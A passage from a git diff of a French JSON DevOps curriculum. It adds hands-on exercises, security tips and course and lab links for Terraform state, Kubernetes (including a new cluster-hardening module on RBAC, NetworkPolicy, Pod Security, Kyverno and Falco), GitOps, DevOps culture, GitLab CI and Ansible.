+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrpWnv05paAdqbFbV6gApHx"
+            },
+            {
+              "type": "cours",
+              "titre": "Écrire du code Terraform",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/ecrire-code/"
+            },
+            {
+              "type": "cours",
+              "titre": "Variables et outputs d’un module",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/modules/variables-outputs-module/"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Terraform gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/terraform"
+            }
+          ]
         },
         {
           "id": "tf-state",
@@ -1833,16 +2991,57 @@
               "legende": "Un backend distant et un module",
               "code": "terraform {\n  backend \"azurerm\" {\n    resource_group_name  = \"rg-tfstate\"\n    storage_account_name = \"sttfstateequipe\"\n    container_name       = \"tfstate\"\n    key                  = \"app-dev.tfstate\"\n  }\n}\n\nmodule \"reseau\" {\n  source        = \"./modules/reseau\"\n  address_space = [\"10.0.0.0/16\"]\n}"
             },
-            "a_retenir": "Le state est partagé, verrouillé et protégé ; on ne le modifie qu'avec les commandes terraform state. Les modules évitent de réécrire la même infrastructure."
-          }
+            "a_retenir": "Le state est partagé, verrouillé et protégé ; on ne le modifie qu'avec les commandes terraform state. Les modules évitent de réécrire la même infrastructure.",
+            "a_reproduire": [
+              "Lance terraform state list après un apply, puis terraform state show sur une ressource.",
+              "Ouvre le fichier terraform.tfstate et cherche les valeurs en clair.",
+              "Configure un backend distant (par exemple le backend HTTP de GitLab) et migre ton state."
+            ],
+            "securite": {
+              "texte": "Le state contient souvent des secrets en clair : stocke-le dans un backend chiffré, avec des accès restreints et un verrou, jamais dans Git.",
+              "codex": "state-terraform"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Terraform : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrpWnv05paAdqbFbV6gApHx"
+            },
+            {
+              "type": "cours",
+              "titre": "Comprendre le state",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/state/comprendre-state/"
+            },
+            {
+              "type": "cours",
+              "titre": "Backends Terraform",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/state/backends-terraform/"
+            },
+            {
+              "type": "cours",
+              "titre": "Verrouillage du state",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/provisionnement/terraform/state/verrouillage-state/"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Terraform gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/terraform"
+            }
+          ]
         }
       ]
     },
     {
       "id": "kubernetes",
       "label": "Kubernetes — Orchestration et GitOps",
-      "description": "Cluster, pod, deployment, ReplicaSet, namespace, ConfigMap, Secret, Service, Ingress, probes, kubectl, Helm, GitOps, Argo CD",
-      "resume": "Kubernetes fait tourner des conteneurs sur un ensemble de machines : il les place, les redémarre, les met à l'échelle et les expose. Tu vas apprendre les objets de base, le réseau, le diagnostic avec kubectl, puis le déploiement en GitOps avec Argo CD.",
+      "description": "Cluster, pod, deployment, ReplicaSet, namespace, ConfigMap, Secret, Service, Ingress, probes, kubectl, Helm, GitOps, Argo CD, RBAC, NetworkPolicy, Pod Security, Kyverno, Falco",
+      "resume": "Kubernetes fait tourner des conteneurs sur un ensemble de machines : il les place, les redémarre, les met à l'échelle et les expose. Tu vas apprendre les objets de base, le réseau, le diagnostic avec kubectl, le déploiement en GitOps avec Argo CD, puis la sécurité du cluster.",
       "icon": "boxes",
       "couleur": "#326CE5",
       "priorite": "P1",
@@ -1857,7 +3056,10 @@
         "Ingress",
         "probes",
         "kubectl",
-        "GitOps"
+        "GitOps",
+        "RBAC",
+        "NetworkPolicy",
+        "Pod Security"
       ],
       "sous_modules": [
         {
@@ -1905,14 +3107,53 @@
               "legende": "Un Deployment de trois réplicas",
               "code": "apiVersion: apps/v1\nkind: Deployment\nmetadata: { name: api, namespace: demo }\nspec:\n  replicas: 3\n  selector: { matchLabels: { app: api } }\n  template:\n    metadata: { labels: { app: api } }\n    spec:\n      containers:\n        - name: api\n          image: registry.gitlab.com/equipe/api:3f2a9c1\n          envFrom: [{ configMapRef: { name: api-config } }]"
             },
-            "a_retenir": "On ne gère pas des pods, on gère des Deployments qui gèrent des pods. Un Secret Kubernetes est seulement encodé en base64, pas chiffré par défaut."
+            "a_retenir": "On ne gère pas des pods, on gère des Deployments qui gèrent des pods. Un Secret Kubernetes est seulement encodé en base64, pas chiffré par défaut.",
+            "a_reproduire": [
+              "Crée un Deployment de trois réplicas avec kubectl apply -f, puis supprime un pod et regarde-le revenir.",
+              "Crée une ConfigMap et injecte-la dans le pod en variables d'environnement.",
+              "Crée un Secret, puis décode-le avec base64 -d pour constater qu'il n'est pas chiffré."
+            ],
+            "securite": {
+              "texte": "Un Secret n'est qu'encodé : active le chiffrement au repos d'etcd, limite qui peut lire les Secrets avec RBAC, et ne versionne jamais un Secret en clair (utilise SOPS ou un gestionnaire externe).",
+              "codex": "configmap-secret"
+            }
           },
           "ressources": [
             {
               "type": "video",
-              "titre": "Kubernetes Tutorial for Beginners",
+              "titre": "Formation Kubernetes",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqfzaosSgX2XEKpse5VY2v5"
+            },
+            {
+              "type": "video",
+              "titre": "Kubernetes Tutorial for Beginners (en anglais)",
               "source": "TechWorld with Nana",
               "url": "https://www.youtube.com/watch?v=X48VuDVv0do"
+            },
+            {
+              "type": "cours",
+              "titre": "Les pods",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/pods/"
+            },
+            {
+              "type": "cours",
+              "titre": "Les Deployments",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/deployments/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bac à sable Kubernetes",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/kubernetes"
+            },
+            {
+              "type": "lab",
+              "titre": "Labs Kubernetes gratuits",
+              "source": "KodeKloud",
+              "url": "https://kodekloud.com/free-labs/kubernetes"
             },
             {
               "type": "doc",
@@ -1925,12 +3166,6 @@
               "titre": "Deployments",
               "source": "kubernetes.io",
               "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/"
-            },
-            {
-              "type": "lab",
-              "titre": "Bac à sable Kubernetes",
-              "source": "Killercoda",
-              "url": "https://killercoda.com/playgrounds/scenario/kubernetes"
             }
           ]
         },
@@ -1979,9 +3214,60 @@
               "legende": "Un Service et un Ingress pour l'API",
               "code": "apiVersion: v1\nkind: Service\nmetadata: { name: api }\nspec:\n  selector: { app: api }\n  ports: [{ port: 80, targetPort: 8080 }]\n---\napiVersion: networking.k8s.io/v1\nkind: Ingress\nmetadata: { name: api }\nspec:\n  rules:\n    - host: api.exemple.fr\n      http:\n        paths:\n          - path: /\n            pathType: Prefix\n            backend: { service: { name: api, port: { number: 80 } } }"
             },
-            "a_retenir": "Le selector du Service doit correspondre aux labels des pods. Si un Service n'a aucun endpoint, c'est presque toujours un selector qui ne correspond pas."
+            "a_retenir": "Le selector du Service doit correspondre aux labels des pods. Si un Service n'a aucun endpoint, c'est presque toujours un selector qui ne correspond pas.",
+            "a_reproduire": [
+              "Expose un Deployment avec un Service ClusterIP et appelle-le depuis un autre pod par son nom DNS.",
+              "Transforme-le en NodePort et appelle-le depuis le nœud.",
+              "Lance kubectl get endpoints et observe ce qui change quand le label du pod ne correspond plus."
+            ],
+            "securite": {
+              "texte": "Par défaut, tous les pods peuvent se parler. Les NetworkPolicy limitent ce trafic : c'est le sujet de l'étape Sécurité. Isovalent propose des labs gratuits sur Cilium pour les voir en action.",
+              "codex": "service-k8s"
+            }
           },
           "ressources": [
+            {
+              "type": "video",
+              "titre": "Formation Kubernetes",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqfzaosSgX2XEKpse5VY2v5"
+            },
+            {
+              "type": "video",
+              "titre": "Kubernetes Services explained (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=T4Z7visMM4E"
+            },
+            {
+              "type": "video",
+              "titre": "Kubernetes Ingress Tutorial (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=80Ew_fsV4rM"
+            },
+            {
+              "type": "cours",
+              "titre": "Les Services",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/services/"
+            },
+            {
+              "type": "cours",
+              "titre": "L’Ingress",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/ingress/"
+            },
+            {
+              "type": "lab",
+              "titre": "Bac à sable Kubernetes",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/playgrounds/scenario/kubernetes"
+            },
+            {
+              "type": "lab",
+              "titre": "Premiers pas avec Cilium",
+              "source": "Isovalent",
+              "url": "https://isovalent.com/labs/cilium-getting-started/"
+            },
             {
               "type": "doc",
               "titre": "Service",
@@ -1993,12 +3279,6 @@
               "titre": "Ingress",
               "source": "kubernetes.io",
               "url": "https://kubernetes.io/docs/concepts/services-networking/ingress/"
-            },
-            {
-              "type": "lab",
-              "titre": "Bac à sable Kubernetes",
-              "source": "Killercoda",
-              "url": "https://killercoda.com/playgrounds/scenario/kubernetes"
             }
           ]
         },
@@ -2047,9 +3327,54 @@
               "legende": "Diagnostiquer un pod qui ne démarre pas",
               "code": "kubectl get pods -n demo\nkubectl describe pod api-7d9f-xk2 -n demo     # événements en bas\nkubectl logs api-7d9f-xk2 -n demo --previous  # logs du démarrage précédent\nkubectl rollout status deploy/api -n demo\nkubectl rollout undo deploy/api -n demo       # revenir à la version précédente"
             },
-            "a_retenir": "describe pour les événements, logs pour l'application. CrashLoopBackOff = l'application plante ; ImagePullBackOff = l'image ne se télécharge pas."
+            "a_retenir": "describe pour les événements, logs pour l'application. CrashLoopBackOff = l'application plante ; ImagePullBackOff = l'image ne se télécharge pas.",
+            "a_reproduire": [
+              "Déploie une image qui n'existe pas et diagnostique l'ImagePullBackOff avec kubectl describe.",
+              "Ajoute une readiness probe sur un mauvais chemin et observe le pod qui reste « 0/1 ».",
+              "Fixe une limite mémoire trop basse et provoque un OOMKilled."
+            ],
+            "securite": {
+              "texte": "Les requests et limits protègent aussi : sans limite, un pod compromis ou bogué peut affamer tout le nœud. Les events et les logs du cluster sont la première source pour repérer un comportement anormal.",
+              "codex": "probe"
+            }
           },
           "ressources": [
+            {
+              "type": "video",
+              "titre": "Kubernetes v2 pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWo6wiy2G3SjBubF6zXjksap"
+            },
+            {
+              "type": "cours",
+              "titre": "Déboguer une application",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/debug-applications/"
+            },
+            {
+              "type": "cours",
+              "titre": "Les probes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/probes/"
+            },
+            {
+              "type": "cours",
+              "titre": "kubectl get, describe, logs",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/outils/kubectl-get-describe-logs-top/"
+            },
+            {
+              "type": "lab",
+              "titre": "What could possibly have gone wrong? Pannes à réparer",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/k8s-what-could-possibly-have-gone-wrong"
+            },
+            {
+              "type": "lab",
+              "titre": "Killer Shell CKAD : exercices guidés",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/killer-shell-ckad"
+            },
             {
               "type": "doc",
               "titre": "Déboguer des pods",
@@ -2115,9 +3440,60 @@
               "legende": "Une Application Argo CD",
               "code": "apiVersion: argoproj.io/v1alpha1\nkind: Application\nmetadata: { name: api, namespace: argocd }\nspec:\n  project: default\n  source:\n    repoURL: https://gitlab.com/equipe/deploiements.git\n    path: api/overlays/prod\n    targetRevision: main\n  destination: { server: https://kubernetes.default.svc, namespace: api }\n  syncPolicy: { automated: { prune: true, selfHeal: true } }"
             },
-            "a_retenir": "En GitOps, on ne fait plus kubectl apply à la main : on modifie Git, et le cluster suit. Revenir en arrière, c'est revenir à un commit."
+            "a_retenir": "En GitOps, on ne fait plus kubectl apply à la main : on modifie Git, et le cluster suit. Revenir en arrière, c'est revenir à un commit.",
+            "a_reproduire": [
+              "Installe un chart Helm, change une valeur avec --set, puis reviens en arrière avec helm rollback.",
+              "Installe Argo CD et crée une Application qui suit un dépôt Git d'exemple.",
+              "Modifie une ressource à la main dans le cluster et regarde Argo CD la corriger."
+            ],
+            "securite": {
+              "texte": "En GitOps, Git devient la porte d'entrée de la production : protège la branche suivie, exige des relectures, et vérifie les charts tiers avant de les installer (version épinglée, source connue).",
+              "codex": "gitops"
+            }
           },
           "ressources": [
+            {
+              "type": "video",
+              "titre": "Helm : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqIeLqU1194K-LS1O5m2lDd"
+            },
+            {
+              "type": "video",
+              "titre": "What is Helm in Kubernetes? (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=-ykwb1d0DXU"
+            },
+            {
+              "type": "video",
+              "titre": "ArgoCD Tutorial for Beginners (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=MeU5_k9ssrs"
+            },
+            {
+              "type": "cours",
+              "titre": "Helm",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/outils/helm/"
+            },
+            {
+              "type": "cours",
+              "titre": "Argo CD",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/argocd/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Helm",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/helm"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Argo",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/argo"
+            },
             {
               "type": "doc",
               "titre": "Démarrer avec Helm",
@@ -2129,6 +3505,140 @@
               "titre": "Démarrer avec Argo CD",
               "source": "argo-cd.readthedocs.io",
               "url": "https://argo-cd.readthedocs.io/en/stable/getting_started/"
+            }
+          ]
+        },
+        {
+          "id": "k8s-securite",
+          "label": "Sécuriser un cluster",
+          "resume": "RBAC, NetworkPolicy, Pod Security et les outils qui vérifient tout ça : kube-bench, Trivy, Kubescape, Kyverno et Falco. Tu sauras lire un audit et durcir un déploiement.",
+          "comprendre": {
+            "objectifs": [
+              "Limiter les droits avec RBAC et les comptes de service",
+              "Filtrer le trafic entre pods avec des NetworkPolicy",
+              "Durcir un pod avec Pod Security et securityContext",
+              "Choisir le bon outil : audit, scan, politique ou détection"
+            ],
+            "notions": [
+              {
+                "titre": "RBAC : qui peut faire quoi",
+                "texte": "Un Role liste des actions autorisées (verbes) sur des ressources, dans un namespace. Un RoleBinding l'attribue à un utilisateur ou à un compte de service. Les pods utilisent un ServiceAccount : donne-lui seulement les droits nécessaires, et aucun s'il ne parle pas à l'API.",
+                "codex": "rbac"
+              },
+              {
+                "titre": "NetworkPolicy : qui parle à qui",
+                "texte": "Par défaut, tous les pods peuvent se joindre. Une NetworkPolicy sélectionne des pods et liste le trafic autorisé. Une bonne pratique : tout refuser par défaut dans le namespace, puis ouvrir flux par flux. Il faut un plugin réseau qui les applique, comme Cilium ou Calico.",
+                "codex": "networkpolicy"
+              },
+              {
+                "titre": "Pod Security : durcir le conteneur",
+                "texte": "Le securityContext d'un pod fixe runAsNonRoot, readOnlyRootFilesystem, allowPrivilegeEscalation: false et retire les capabilities. Pod Security Admission applique des niveaux (privileged, baseline, restricted) par namespace grâce à un simple label.",
+                "codex": "pod-security"
+              },
+              {
+                "titre": "Quatre familles d’outils",
+                "texte": "Auditer la configuration du cluster : kube-bench (règles CIS) et Kubescape. Scanner les images et manifestes : Trivy. Imposer des règles à l'entrée : Kyverno refuse un pod qui ne les respecte pas. Détecter pendant l'exécution : Falco signale un shell ouvert dans un conteneur ou la lecture de /etc/shadow.",
+                "codex": "kyverno"
+              }
+            ],
+            "schema": {
+              "titre": "Sécuriser à chaque moment",
+              "etapes": [
+                "Construire : Trivy",
+                "Admettre : Kyverno, Pod Security",
+                "Exécuter : RBAC, NetworkPolicy",
+                "Surveiller : Falco",
+                "Auditer : kube-bench, Kubescape"
+              ]
+            },
+            "exemple": {
+              "legende": "Un pod durci et une politique « tout refuser »",
+              "code": "apiVersion: v1\nkind: Pod\nmetadata: { name: api, namespace: shop }\nspec:\n  serviceAccountName: api\n  automountServiceAccountToken: false\n  securityContext: { runAsNonRoot: true, seccompProfile: { type: RuntimeDefault } }\n  containers:\n    - name: api\n      image: registry.gitlab.com/equipe/api@sha256:4f9c…\n      securityContext:\n        allowPrivilegeEscalation: false\n        readOnlyRootFilesystem: true\n        capabilities: { drop: [ALL] }\n---\napiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: { name: tout-refuser, namespace: shop }\nspec:\n  podSelector: {}\n  policyTypes: [Ingress, Egress]"
+            },
+            "a_retenir": "Moindre privilège partout : un compte de service sans droits inutiles, des pods non root sans capabilities, et un réseau fermé par défaut. Les outils vérifient, mais c'est la configuration qui protège.",
+            "a_reproduire": [
+              "Crée un ServiceAccount, un Role en lecture seule sur les pods et un RoleBinding, puis teste avec kubectl auth can-i --as.",
+              "Applique une NetworkPolicy « tout refuser » et vérifie qu'un pod ne joint plus l'autre, puis ouvre seulement le flux voulu.",
+              "Pose le label pod-security.kubernetes.io/enforce=restricted sur un namespace et essaie d'y lancer un pod root.",
+              "Lance kube-bench ou Kubescape sur le cluster du lab et lis les trois premiers échecs."
+            ],
+            "securite": {
+              "texte": "Pour aller plus loin : la chaîne d'approvisionnement (SBOM, signature d'image avec Cosign vérifiée par Kyverno), le chiffrement des Secrets au repos et l'audit des appels à l'API. Les scénarios Killer Shell CKS et les conférences de la CNCF sont la suite logique.",
+              "codex": "falco"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Kubernetes Security Best Practices (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=oBf5lrmquYI"
+            },
+            {
+              "type": "cours",
+              "titre": "RBAC",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/rbac/"
+            },
+            {
+              "type": "cours",
+              "titre": "Network Policies",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/network-policies/"
+            },
+            {
+              "type": "cours",
+              "titre": "Pod Security Standards",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/securiser/pod-security-standards/"
+            },
+            {
+              "type": "cours",
+              "titre": "Kyverno",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/securiser/kyverno/"
+            },
+            {
+              "type": "cours",
+              "titre": "Falco",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/securiser/falco/"
+            },
+            {
+              "type": "cours",
+              "titre": "Kubescape",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/securiser/conteneurs/kubescape/"
+            },
+            {
+              "type": "cours",
+              "titre": "Benchmark CIS (kube-bench)",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/conteneurs/orchestrateurs/kubernetes/securiser/cis-benchmark/"
+            },
+            {
+              "type": "video",
+              "titre": "Conférences KubeCon et retours d’expérience (en anglais)",
+              "source": "CNCF",
+              "url": "https://www.youtube.com/@cncf/videos"
+            },
+            {
+              "type": "lab",
+              "titre": "Killer Shell CKS : sécurité Kubernetes",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/killer-shell-cks"
+            },
+            {
+              "type": "lab",
+              "titre": "Network Policies avec Cilium",
+              "source": "Isovalent",
+              "url": "https://isovalent.com/labs/cilium-network-policies/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Falco",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/falco"
             }
           ]
         }
@@ -2201,9 +3711,44 @@
               "legende": "DevOps en une phrase par pilier",
               "code": "Culture      → Dev et Ops partagent les mêmes objectifs\nAutomation   → build, tests et déploiements automatisés\nLean         → petits lots, moins d'attente\nMeasurement  → des métriques pour décider (DORA)\nSharing      → documentation, revues, post-mortems partagés"
             },
-            "a_retenir": "Les outils servent la culture, pas l'inverse. Un pipeline ne rend pas une équipe DevOps si chacun garde son silo."
+            "a_retenir": "Les outils servent la culture, pas l'inverse. Un pipeline ne rend pas une équipe DevOps si chacun garde son silo.",
+            "a_reproduire": [
+              "Dessine le chemin d'un changement dans ton équipe ou ton projet, de l'idée à la production, avec le temps d'attente de chaque étape.",
+              "Repère l'étape la plus longue et propose une amélioration.",
+              "Classe trois pratiques de ton projet dans les piliers de CALMS."
+            ],
+            "securite": {
+              "texte": "DevSecOps, c'est la même culture appliquée à la sécurité : la sécurité est l'affaire de toute l'équipe, dès le début (shift left), et automatisée dans le pipeline plutôt que vérifiée à la fin.",
+              "codex": "devops"
+            }
           },
-          "priorite": "P1"
+          "priorite": "P1",
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Devenir DevOps : CI/CD",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrBPMKFniOiMyLMdxlgFhrG"
+            },
+            {
+              "type": "video",
+              "titre": "What is DevOps? DevOps vs SRE (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=0yWAtQ6wYNM"
+            },
+            {
+              "type": "cours",
+              "titre": "La culture DevOps",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/culture-devops/"
+            },
+            {
+              "type": "cours",
+              "titre": "Three Ways et CALMS",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/three-ways-calms/"
+            }
+          ]
         },
         {
           "id": "culture-mesure",
@@ -2250,8 +3795,43 @@
               "legende": "Trame d'un post-mortem",
               "code": "1. Résumé : impact, durée, utilisateurs touchés\n2. Chronologie : détection, diagnostic, correction\n3. Causes : techniques et organisationnelles\n4. Ce qui a bien fonctionné\n5. Actions : responsable et échéance pour chacune"
             },
-            "a_retenir": "On mesure pour s'améliorer, pas pour juger. Un post-mortem réussi se termine par des actions, pas par un nom."
-          }
+            "a_retenir": "On mesure pour s'améliorer, pas pour juger. Un post-mortem réussi se termine par des actions, pas par un nom.",
+            "a_reproduire": [
+              "Pour un projet que tu connais, estime les quatre métriques DORA, même grossièrement.",
+              "Écris le post-mortem sans blâme d'une panne que tu as vécue (ou d'un TP qui a mal tourné).",
+              "Liste deux actions qui réduiraient le délai de mise en production."
+            ],
+            "securite": {
+              "texte": "Les incidents de sécurité méritent aussi un post-mortem sans blâme. Mesure par exemple le temps pour corriger une faille critique : c'est un bon indicateur de la maturité DevSecOps.",
+              "codex": "post-mortem"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "What is DevOps? DevOps vs SRE (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=0yWAtQ6wYNM"
+            },
+            {
+              "type": "cours",
+              "titre": "Les métriques DORA",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/dora/"
+            },
+            {
+              "type": "cours",
+              "titre": "Incidents et post-mortems",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/incidents-postmortems/"
+            },
+            {
+              "type": "doc",
+              "titre": "DORA",
+              "source": "dora.dev",
+              "url": "https://dora.dev/"
+            }
+          ]
         }
       ]
     },
@@ -2319,8 +3899,49 @@
               "legende": "Un modèle partagé et son utilisation",
               "code": "include:\n  - project: equipe/ci-templates\n    ref: v2.1.0\n    file: docker.yml        # définit .build-docker\n\nbuild_image:\n  extends: .build-docker\n  variables:\n    DOCKERFILE: api/Dockerfile"
             },
-            "a_retenir": "include apporte les définitions, extends les spécialise. On fige la version du modèle partagé, comme une dépendance."
-          }
+            "a_retenir": "include apporte les définitions, extends les spécialise. On fige la version du modèle partagé, comme une dépendance.",
+            "a_reproduire": [
+              "Déplace un job commun dans un fichier partagé et inclus-le avec include.",
+              "Crée un job modèle caché (.deploy) et deux jobs qui l'étendent.",
+              "Déclare un environnement staging et retrouve-le dans l'interface de GitLab."
+            ],
+            "securite": {
+              "texte": "Un template partagé est exécuté par tous les projets qui l'incluent : épingle sa version (ref) et limite qui peut le modifier, sinon une seule modification malveillante touche toute l'entreprise.",
+              "codex": "include-gitlab"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "GitLab CI/CD : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrRoZZXv0xf71mvT4E0QDOF"
+            },
+            {
+              "type": "cours",
+              "titre": "Templates et include",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/industrialisation/templates/"
+            },
+            {
+              "type": "cours",
+              "titre": "extends et ancres",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/industrialisation/extends-anchors/"
+            },
+            {
+              "type": "cours",
+              "titre": "Environnements",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/environnements/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            }
+          ]
         },
         {
           "id": "gl-securite",
@@ -2368,8 +3989,49 @@
               "legende": "Activer les analyses GitLab",
               "code": "include:\n  - template: Jobs/SAST.gitlab-ci.yml\n  - template: Jobs/Secret-Detection.gitlab-ci.yml\n  - template: Jobs/Dependency-Scanning.gitlab-ci.yml"
             },
-            "a_retenir": "Le SAST regarde ton code, l'analyse des dépendances le code des autres, la détection de secrets ce qui n'aurait jamais dû être commité."
-          }
+            "a_retenir": "Le SAST regarde ton code, l'analyse des dépendances le code des autres, la détection de secrets ce qui n'aurait jamais dû être commité.",
+            "a_reproduire": [
+              "Active les templates SAST et Secret Detection dans un projet de test.",
+              "Ajoute volontairement un faux secret et une dépendance vulnérable, puis lis les rapports.",
+              "Configure une règle qui bloque la merge request en cas de faille critique."
+            ],
+            "securite": {
+              "texte": "Un scanner qui alerte sans que personne ne lise les résultats ne sert à rien : définis qui traite quoi, et dans quel délai, selon la gravité.",
+              "codex": "sast"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "GitLab CI/CD : tutos et formation",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWrRoZZXv0xf71mvT4E0QDOF"
+            },
+            {
+              "type": "cours",
+              "titre": "Les scanners de sécurité GitLab",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/fondamentaux/securite-scanners/"
+            },
+            {
+              "type": "cours",
+              "titre": "Supply chain",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/securite/supply-chain/"
+            },
+            {
+              "type": "cours",
+              "titre": "Attaques sur les pipelines",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/pipeline-cicd/gitlab/securite/attaques-pipelines/"
+            },
+            {
+              "type": "lab",
+              "titre": "Cours GitLab pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/parker-smits/course/gitlab"
+            }
+          ]
         }
       ]
     },
@@ -2439,8 +4101,43 @@
               "legende": "Un inventaire et deux commandes",
               "code": "# inventaire.ini\n[web]\nweb1.exemple.fr\nweb2.exemple.fr\n\n[db]\ndb1.exemple.fr\n\n# commandes\nansible all -i inventaire.ini -m ping\nansible web -i inventaire.ini -b -m apt -a \"name=nginx state=present\""
             },
-            "a_retenir": "On décrit un état (state=present), pas une commande. Relancé, le module ne change rien si l'état est déjà atteint."
-          }
+            "a_retenir": "On décrit un état (state=present), pas une commande. Relancé, le module ne change rien si l'état est déjà atteint.",
+            "a_reproduire": [
+              "Écris un inventaire avec deux machines et teste-les avec ansible all -m ping.",
+              "Installe un paquet sur toutes les machines avec une commande ad hoc.",
+              "Relance la même commande et constate qu'Ansible indique « ok » au lieu de « changed »."
+            ],
+            "securite": {
+              "texte": "Ansible se connecte en SSH avec les droits de son compte : utilise un compte dédié, des clés, et become seulement là où c'est nécessaire.",
+              "codex": "ansible"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Ansible : débutant et plus",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqddRFKoOkPpGTim56pj5H6"
+            },
+            {
+              "type": "video",
+              "titre": "What is Ansible (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=1id6ERvfozo"
+            },
+            {
+              "type": "cours",
+              "titre": "Découvrir Ansible",
